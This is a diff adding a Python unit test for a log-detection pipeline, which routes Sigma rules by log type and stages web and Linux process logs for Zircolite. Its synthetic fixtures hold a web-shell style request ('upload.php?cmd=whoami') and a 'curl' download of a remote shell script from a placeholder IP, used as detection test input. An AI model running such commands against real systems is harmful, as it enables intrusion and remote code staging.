@@ -549,6 +549,55 @@ class TestLangGraphFramework(unittest.TestCase):
             self.assertNotIn("TA0003", pred_chk["ta_physical_ids"])
             ev_store.close()
 
+    def test_8_v9_routed_sigma_buckets_and_web_linux_staging(self) -> None:
+        from submission_agent.zircolite_tool import ZircoliteRunner, split_rulesets_by_log_type
+
+        rules_p = Path(__file__).resolve().parent.parent / "rules" / "final_rules.json"
+        self.assertTrue(rules_p.is_file())
+        with tempfile.TemporaryDirectory() as td:
+            root = Path(td)
+            buckets = split_rulesets_by_log_type([rules_p], root / "routed")
+            for b in ("security", "sysmon", "linux", "web", "zeek_dns", "zeek_http"):
+                self.assertIn(b, buckets)
+                self.assertTrue(buckets[b].is_file())
+            total_routed = sum(len(json.loads(p.read_text(encoding="utf-8"))) for p in buckets.values())
+            self.assertGreaterEqual(total_routed, 1456)
+
+            _, idx_p, data_d = _create_synthetic_scenario(root)
+            # Add a web_access.log + Linux ECAR event
+            web_dir = data_d / "WEB-01"
+            web_dir.mkdir(parents=True, exist_ok=True)
+            (web_dir / "web_access.log").write_text(
+                '198.51.100.77 - - [01/Jan/2024:00:00:10 +0000] "POST /upload.php?cmd=whoami HTTP/1.1" 200 123 "-" "curl/8.0"\n',
+                encoding="utf-8",
+            )
+            lnx_dir = data_d / "APP-LNX-01"
+            lnx_dir.mkdir(parents=True, exist_ok=True)
+            (lnx_dir / "ecar.json").write_text(
+                json.dumps({"hostname": "app-lnx-01", "timestamp_ms": 1704067205000, "object": "PROCESS", "action": "CREATE", "properties": {"image_path": "/usr/bin/curl", "command_line": "curl http://198.51.100.77/a.sh"}}) + "\n",
+                encoding="utf-8",
+            )
+            idx = json.loads(idx_p.read_text(encoding="utf-8"))
+            idx["pr-web1"] = {"filepath": "data/WEB-01/web_access.log", "linenumber": 1}
+            idx["pr-lnx1"] = {"filepath": "data/APP-LNX-01/ecar.json", "linenumber": 1}
+            idx_p.write_text(json.dumps(idx), encoding="utf-8")
+
+            ls = ScenarioLogStore("v9_scen", idx_p, data_d)
+            zr = ZircoliteRunner(ls, root / "zr")
+            web_out = root / "web.jsonl"
+            self.assertEqual(zr._stage_web_bucket_jsonl(["data/WEB-01/web_access.log"], web_out), 1)
+            web_rec = json.loads(web_out.read_text(encoding="utf-8").splitlines()[0])
+            self.assertEqual(web_rec["sc-status"], 200)
+            self.assertEqual(web_rec["cs-method"], "POST")
+            self.assertEqual(web_rec["physical_record_id"], "pr-web1")
+
+            win_out = root / "win.jsonl"
+            lnx_out = root / "lnx.jsonl"
+            ecar_fps = [i.filepath for i in ls.files if i.abs_path.name == "ecar.json"]
+            wc, lc = zr._stage_ecar_buckets_jsonl(ecar_fps, [], win_out, lnx_out)
+            self.assertGreaterEqual(wc, 1)
+            self.assertEqual(lc, 1)
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
